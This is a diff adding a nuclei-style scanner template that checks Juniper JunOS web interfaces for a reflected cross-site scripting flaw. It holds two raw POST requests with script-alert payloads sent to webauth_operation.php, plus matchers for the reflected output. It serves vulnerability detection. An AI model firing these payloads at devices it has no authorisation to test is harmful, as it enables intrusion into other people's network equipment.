@@ -1,0 +1,50 @@
+id: junos-xss
+name: JunOS - Cross-Site Scripting
+author: DhiyaneshDK
+severity: medium
+tags:
+- junos
+- xss
+- vuln
+- nuclei
+references:
+- https://labs.watchtowr.com/the-second-wednesday-of-the-first-month-of-every-quarter-juniper-0day-revisited/
+info:
+  cwe-id: CWE-80
+  imported-from: nuclei
+variables:
+  string: sp
+requests:
+- raw:
+  - 'POST /webauth_operation.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    rs=emit_debug_note&rsargs[]=sp&rsargs[]=<script>alert(''document.domain'');</script>'
+  - 'POST /webauth_operation.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    rs=sajax_show_one_stub&rsargs[]=sp<script>alert(''document.domain'');</script>'
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: or
+  matchers:
+  - type: word
+    name: emit-debug-note-xss
+    condition: and
+    words:
+    - 'ERROR: <script>alert(''document.domain'');</script>'
+    - monospace
+  - type: word
+    name: sajax-show-one-stub-xss
+    condition: and
+    words:
+    - <script>alert('document.domain');</script>
+    - wrapper for
